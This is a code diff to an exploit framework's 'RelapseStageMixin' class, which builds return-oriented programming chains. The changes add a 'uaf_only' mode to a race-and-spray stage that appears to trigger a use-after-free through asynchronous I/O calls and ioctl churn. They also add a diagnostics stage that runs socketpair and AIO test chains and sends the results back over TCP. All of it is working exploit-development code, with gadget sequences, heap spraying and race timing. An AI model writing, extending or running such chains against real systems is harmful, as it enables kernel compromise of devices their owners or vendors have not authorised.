@@ -348,8 +348,9 @@ class RelapseStageMixin:
         r.reload_loop(self._reload_dest(), size=self.RELOAD_SIZE, conn_fd_loc=self.CONN_FD_LOC)
         return r.build(auto_ending=False)
 
-    def stage_race_fire(self, group_count):
-        print(f'[relapse] Stage: race_fire')
+    def stage_race_fire(self, group_count, uaf_only=False):
+        label = 'uaf_only' if uaf_only else 'full'
+        print(f'[relapse] Stage: race_fire ({label})')
         r = self._new_rop()
         S = self.SCRATCH
         t = self.tune
@@ -360,21 +361,23 @@ class RelapseStageMixin:
         req_size = AIO_REQ_SIZE
         n_reqs = t['requests']
         churn_req = (0x80000000 | ((n_reqs * req_size) << 16) | 0x4101) & 0xFFFFFFFF
-        for _ in range(t['churn_before']):
-            r.ioctl_n(0xFFFFFFFF, churn_req, nodes_buf)
+        if not uaf_only:
+            for _ in range(t['churn_before']):
+                r.ioctl_n(0xFFFFFFFF, churn_req, nodes_buf)
         timeout_buf = S + 0x1F00
         r.aio_multi_wait_mode0(group_ids_addr, group_count,
                                 states_buf, timeout_buf)
         r.pop_rdi(S + 0x1F20); r.store()
-        for _ in range(t['churn_after']):
-            r.ioctl_n(0xFFFFFFFF, churn_req, nodes_buf)
-        for i in range(t['sprays']):
-            r.align()
-            r.pop_rdi(nodes_buf); r.pop_rsi(n_reqs)
-            r.pop_rdx(3); r.pop_rcx(spray_ids + i * n_reqs * 4)
-            r.call_lk('aio_submit_read')
-            if i == 0:
-                r.pop_rdi(S + 0x1F24); r.store()
+        if not uaf_only:
+            for _ in range(t['churn_after']):
+                r.ioctl_n(0xFFFFFFFF, churn_req, nodes_buf)
+            for i in range(t['sprays']):
+                r.align()
+                r.pop_rdi(nodes_buf); r.pop_rsi(n_reqs)
+                r.pop_rdx(3); r.pop_rcx(spray_ids + i * n_reqs * 4)
+                r.call_lk('aio_submit_read')
+                if i == 0:
+                    r.pop_rdi(S + 0x1F24); r.store()
         r.align()
         r.pop_rdi(group_ids_addr); r.pop_rsi(group_count)
         r.pop_rdx(states_buf)
@@ -1136,4 +1139,125 @@ class RelapseStageMixin:
 
         msg_off = r.place(msg.encode() + b'\x00')
         r.set(m0, r.addr(msg_off))
+        return r.build(auto_ending=False)
+
+    def stage_diag(self, test_name='ping'):
+        print(f'[relapse] Stage: diag ({test_name})')
+        r = self._new_rop()
+        S = self.SCRATCH
+        result_buf = S + 0x1F00
+        r.phase0()
+        r.nop()
+        diag_msg_slot = r.pos() + 8
+        r.pop_rdi(0); r.call_n(rop.N_SENDNOTIF)
+        if test_name == 'ping':
+            r.pop_rax(0xDEAD0001)
+            r.pop_rdi(result_buf); r.store()
+            r.pop_rax(0xCAFE0001)
+            r.pop_rdi(result_buf + 4); r.store()
+        elif test_name == 'socketpair':
+            pair_addr = S + 0x100
+            r.align()
+            r.pop_rdi(AF_UNIX); r.pop_rsi(SOCK_STREAM)
+            r.pop_rdx(0); r.pop_rcx(pair_addr)
+            r.call_lk('socketpair')
+            r.pop_rdi(result_buf); r.store()
+            r.pop_rdi(pair_addr)
+            r.qw(r._lc(rop.LC_LOAD_RDI))
+            r.pop_rdi(result_buf + 4); r.store()
+        elif test_name == 'aio_submit':
+            pair_addr = S + 0x100
+            req_buf = S + 0x200
+            sink_buf = S + 0x300
+            id_out = S + 0x400
+            r.align()
+            r.pop_rdi(AF_UNIX); r.pop_rsi(SOCK_STREAM)
+            r.pop_rdx(0); r.pop_rcx(pair_addr)
+            r.call_lk('socketpair')
+            r.pop_rax(0)
+            r.pop_rdi(req_buf); r.store()
+            r.pop_rax(1)
+            r.pop_rdi(req_buf + 0x08); r.store()
+            r.pop_rax(sink_buf)
+            r.pop_rdi(req_buf + 0x10); r.store()
+            r.pop_rax(0)
+            r.pop_rdi(req_buf + 0x18); r.store()
+            r.pop_rdi(pair_addr)
+            r.qw(r._lc(rop.LC_LOAD_RDI))
+            r.pop_rdi(req_buf + 0x20); r.store()
+            r.align()
+            r.pop_rdi(req_buf); r.pop_rsi(1)
+            r.pop_rdx(3); r.pop_rcx(id_out)
+            r.call_lk('aio_submit_read')
+            r.pop_rdi(result_buf); r.store()
+            r.pop_rdi(id_out)
+            r.qw(r._lc(rop.LC_LOAD_RDI))
+            r.pop_rdi(result_buf + 4); r.store()
+        elif test_name == 'aio_poll':
+            pair_addr = S + 0x100
+            req_buf = S + 0x200
+            sink_buf = S + 0x300
+            id_out = S + 0x400
+            states_buf = S + 0x410
+            r.align()
+            r.pop_rdi(AF_UNIX); r.pop_rsi(SOCK_STREAM)
+            r.pop_rdx(0); r.pop_rcx(pair_addr)
+            r.call_lk('socketpair')
+            r.pop_rax(0)
+            r.pop_rdi(req_buf); r.store()
+            r.pop_rax(1)
+            r.pop_rdi(req_buf + 0x08); r.store()
+            r.pop_rax(sink_buf)
+            r.pop_rdi(req_buf + 0x10); r.store()
+            r.pop_rax(0)
+            r.pop_rdi(req_buf + 0x18); r.store()
+            r.pop_rdi(pair_addr)
+            r.qw(r._lc(rop.LC_LOAD_RDI))
+            r.pop_rdi(req_buf + 0x20); r.store()
+            r.align()
+            r.pop_rdi(req_buf); r.pop_rsi(1)
+            r.pop_rdx(3); r.pop_rcx(id_out)
+            r.call_lk('aio_submit_read')
+            r.sleep(200000)
+            r.align()
+            r.pop_rdi(id_out); r.pop_rsi(1)
+            r.pop_rdx(states_buf)
+            r.call_lk('aio_multi_poll')
+            r.pop_rdi(states_buf)
+            r.qw(r._lc(rop.LC_LOAD_RDI))
+            r.pop_rdi(result_buf); r.store()
+            r.pop_rdi(id_out)
+            r.qw(r._lc(rop.LC_LOAD_RDI))
+            r.pop_rdi(result_buf + 4); r.store()
+        elif test_name == 'setup_mini':
+            n = 2
+            for i in range(n):
+                self._emit_socketpair_aio(
+                    r,
+                    pair_addr=S + 0x100 + i * 8,
+                    req_buf=S + 0x200,
+                    sink_buf=S + 0x300,
+                    id_out=S + 0x400 + i * 4)
+            r.sleep(200000)
+            r.align()
+            r.pop_rdi(S + 0x400); r.pop_rsi(n)
+            r.pop_rdx(S + 0x410)
+            r.call_lk('aio_multi_poll')
+            r.pop_rdi(S + 0x410)
+            r.qw(r._lc(rop.LC_LOAD_RDI))
+            r.pop_rdi(result_buf); r.store()
+            r.pop_rdi(S + 0x400)
+            r.qw(r._lc(rop.LC_LOAD_RDI))
+            r.pop_rdi(result_buf + 4); r.store()
+        elif test_name == 'getpid':
+            r.call_lk('getpid')
+            r.pop_rdi(result_buf + 4); r.store()
+            r.pop_rax(0)
+            r.pop_rdi(result_buf); r.store()
+        buf_slot = r.tcp_send(8)
+        r.set(buf_slot, result_buf)
+        r.sleep(100000)
+        r.reload_loop(self._reload_dest(), size=self.RELOAD_SIZE, conn_fd_loc=self.CONN_FD_LOC)
+        diag_msg_off = r.place(f'DIAG:{test_name}\x00'.encode())
+        r.set(diag_msg_slot, r.addr(diag_msg_off))
         return r.build(auto_ending=False)
